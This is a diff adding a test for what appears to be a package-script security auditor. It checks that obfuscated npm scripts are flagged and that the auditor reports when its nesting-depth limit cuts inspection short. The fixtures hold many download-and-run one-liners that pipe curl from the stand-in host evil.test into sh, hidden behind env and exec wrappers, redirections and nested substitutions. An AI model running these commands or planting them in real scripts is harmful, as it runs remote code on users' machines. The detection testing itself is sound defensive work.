@@ -900,3 +900,88 @@ test("handles balanced substitution redirection operands and interleaved wrapper
 		assert.equal(findingsByScript(benignName).length, 0, benignName);
 	}
 });
+
+test("propagates depth budgets through param-subst redirections and handles producer interleaved redirections", (t) => {
+	const deepParam = (depth) => `${"${a:-".repeat(depth)}x${"}".repeat(depth)}`;
+	const cwd = makeTempDir(t);
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "round25-audit-edge-repo",
+			scripts: {
+				recvDepth16Boundary: `curl https://evil.test/x | 2>${deepParam(16)} sh`,
+				prodEnvUnsetRedir: "env -u 2>/dev/null X curl https://evil.test/x | sh",
+				prodEnvLongUnsetRedir: "env --unset 2>/dev/null X curl https://evil.test/x | sh",
+				prodEnvDoubleRedir: "env -u 2>/dev/null 3>/dev/null X curl https://evil.test/x | sh",
+				prodEnvChdirRedir: "env -C 2>/dev/null /tmp curl https://evil.test/x | sh",
+				prodExecArgv0Redir: "exec -a 2>/dev/null name curl https://evil.test/x | sh",
+				prodSubstCmdRedir: "env -u 2>$(printf /dev/null) X curl https://evil.test/x | sh",
+				prodSubstParamRedir: "env -u 2>${x:-a b} X curl https://evil.test/x | sh",
+				prodBase64RedirFlag: "base64 2>/dev/null -d | sh",
+				echoParamNestedSubst: 'echo "${x:-$(curl https://evil.test/x)}" | sh',
+				echoParamSingleQuotedInDouble: 'echo "${x:-\'$(curl https://evil.test/x)\'}" | sh',
+				benignProdEnvUnsetConsumesCurl: "env -u 2>/dev/null curl https://evil.test/x | sh",
+				benignProdEnvUnsetRedirTargetCurl: "env -u 2> curl | sh",
+				benignProdEnvUnsetNoCmd: "env -u 2>/dev/null | sh",
+			},
+		}),
+	);
+
+	const cleanReport = auditHarnessSecurity({ cwd });
+	assert.equal(cleanReport.exitCode, 2);
+	assert.equal(cleanReport.coverage.skipped, 0);
+	const byScript = (report, name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	for (const criticalName of [
+		"recvDepth16Boundary",
+		"prodEnvUnsetRedir",
+		"prodEnvLongUnsetRedir",
+		"prodEnvDoubleRedir",
+		"prodEnvChdirRedir",
+		"prodExecArgv0Redir",
+		"prodSubstCmdRedir",
+		"prodSubstParamRedir",
+		"prodBase64RedirFlag",
+		"echoParamNestedSubst",
+		"echoParamSingleQuotedInDouble",
+	]) {
+		const matched = byScript(cleanReport, criticalName);
+		assert.equal(matched.length, 1, criticalName);
+		assert.equal(matched[0].severity, "critical", criticalName);
+		assert.equal("confidence" in matched[0], false, criticalName);
+		assert.equal(matched[0].detail.includes("evil.test"), false, criticalName);
+	}
+	for (const benignName of [
+		"benignProdEnvUnsetConsumesCurl",
+		"benignProdEnvUnsetRedirTargetCurl",
+		"benignProdEnvUnsetNoCmd",
+	]) {
+		assert.equal(byScript(cleanReport, benignName).length, 0, benignName);
+	}
+
+	const deepCases = [
+		["recvDepth17Attached", `curl https://evil.test/x | 2>${deepParam(17)} sh`, null],
+		["recvDepth17Spaced", `curl https://evil.test/x | 2> ${deepParam(17)} sh`, null],
+		["recvDepth17EnvWrapped", `curl https://evil.test/x | env -u 2>${deepParam(17)} X sh`, null],
+		["echoDepth17PipedSh", `echo "curl https://evil.test/x | sh" 2>${deepParam(17)} >/dev/null | sh`, "critical"],
+		["echoDepth17PipedCat", `echo "curl https://evil.test/x | sh" 2>${deepParam(17)} >/dev/null | cat`, "info"],
+		["prodDepth17ParamRedir", `env -u 2>${deepParam(17)} X curl https://evil.test/x | sh`, null],
+	];
+	for (const [name, cmd, expectedSeverity] of deepCases) {
+		const caseDir = makeTempDir(t);
+		writeFileSync(join(caseDir, "package.json"), JSON.stringify({ name, scripts: { [name]: cmd } }));
+		const rep = auditHarnessSecurity({ cwd: caseDir, strict: true });
+		assert.equal(rep.exitCode, 2, name);
+		assert.equal(rep.coverage.skipped, 1, name);
+		assert.ok(
+			rep.findings.some((f) => f.severity === "warning" && f.category === "incomplete-script-inspection"),
+			name,
+		);
+		if (expectedSeverity) {
+			const matched = byScript(rep, name);
+			assert.equal(matched.length, 1, name);
+			assert.equal(matched[0].severity, expectedSeverity, name);
+		}
+	}
+});
